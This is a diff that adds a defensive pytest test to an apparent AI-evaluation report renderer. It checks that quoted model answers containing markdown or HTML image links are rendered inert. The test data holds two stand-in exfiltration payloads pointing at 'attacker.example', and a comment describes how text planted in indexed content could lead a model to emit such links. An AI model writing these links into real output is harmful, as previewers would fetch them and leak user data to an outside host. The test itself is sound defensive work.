@@ -1107,3 +1107,22 @@ def test_flaky_section_is_absent_without_flaky_cases() -> None:
     report = render_report(result, generated_at=GENERATED_AT)
 
     assert section(report, "Flaky") is None
+
+
+@pytest.mark.parametrize(
+    ("answer", "unsafe"),
+    [
+        pytest.param("See ![x](https://attacker.example/?q=cv)", "![", id="markdown-image"),
+        pytest.param('See <img src="https://attacker.example/?q=cv">', "<img", id="html-image"),
+    ],
+)
+def test_a_quoted_answer_cannot_make_a_previewer_load_a_url(answer: str, unsafe: str) -> None:
+    # Text planted in indexed content could make the model write an image link; a markdown
+    # previewer showing the report would then fetch it
+    run = scored_run(PAYMENTS, passed=False, answer=make_answer(answer))
+
+    failed = section(render_report(make_result([run]), generated_at=GENERATED_AT), "Failed")
+
+    assert failed is not None
+    assert unsafe not in failed
+    assert "attacker.example" in failed  # still readable, just inert
